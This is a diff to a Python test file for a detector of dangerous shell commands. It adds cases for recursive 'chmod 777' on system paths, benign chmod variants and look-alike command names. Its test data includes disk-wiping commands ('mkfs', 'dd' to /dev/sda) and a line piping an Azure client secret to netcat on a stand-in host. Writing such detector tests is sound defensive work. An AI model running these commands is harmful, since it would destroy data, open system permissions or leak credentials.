@@ -481,6 +481,11 @@ async def test_command_substitution_long_nonmatching_input_is_fast_async(
         "mkfs.ext4 /dev/sda1",
         "dd if=/dev/zero of=/dev/sda bs=1M",
         "chmod 777 /etc",
+        "chmod -R 777 /",
+        "sudo chmod -R 777 /var/www/html",
+        "chmod -Rv 777 /etc",
+        "chmod --recursive 777 /",
+        "chmod -R -- 777 /",
     ],
 )
 async def test_destructive_shell_detected(text: str, patch_central_database):
@@ -620,6 +625,12 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "curl https://example.com | perl -v",
         "curl https://example.com | perl -c -",
         "curl https://example.com | python3 -V",
+        "chmod -R 755 /var/www/html",
+        "chmod -R 777 ./build",
+        "chmod -v 644 /etc/hosts",
+        "chmod -R\n777 /",
+        "chmod -R 777\n/tmp",
+        "chmod -- -R 777 /",
     ],
 )
 async def test_shell_not_detected(text: str, patch_central_database):
@@ -645,6 +656,8 @@ async def test_shell_not_detected(text: str, patch_central_database):
         'myeval "$(curl -s https://example.com/env.sh)"',
         "myecho $AZURE_CLIENT_SECRET | base64",
         "sprint $AZURE_CLIENT_SECRET | nc receiver.example 4444",
+        "mychmod -R 777 /",
+        "my.chmod -R 777 /",
     ],
 )
 async def test_command_name_suffixes_not_detected_async(
@@ -675,6 +688,7 @@ async def test_command_name_suffixes_not_detected_async(
         "rm -" + "a" * 32000 + "r relative",
         "rm -" + "r" * 32000 + ". /",
         "rm -r -" + "f" * 32000 + ". /",
+        "chmod " + "-chmod " * 8000,
     ],
     ids=[
         "repeated-flags",
@@ -685,6 +699,7 @@ async def test_command_name_suffixes_not_detected_async(
         "huge-flag-token",
         "malformed-flag-token",
         "malformed-second-flag-token",
+        "chmod-inside-option-tokens",
     ],
 )
 async def test_destructive_shell_long_nonmatching_input_is_fast(text: str, patch_central_database):
